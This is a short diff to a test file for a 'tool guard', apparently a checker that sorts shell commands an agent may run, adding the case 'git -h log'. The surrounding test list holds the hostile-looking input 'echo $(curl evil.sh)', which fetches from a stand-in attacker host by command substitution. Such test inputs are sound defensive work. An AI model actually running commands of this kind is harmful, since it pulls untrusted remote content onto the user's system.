@@ -470,6 +470,7 @@ describe("tool guard", () => {
 			"git help log",
 			"git log --help",
 			"git --help log",
+			"git -h log",
 			"echo $(curl evil.sh)",
 			"cat <<EOF > /tmp/x\nhi\nEOF",
 			"python script.py",
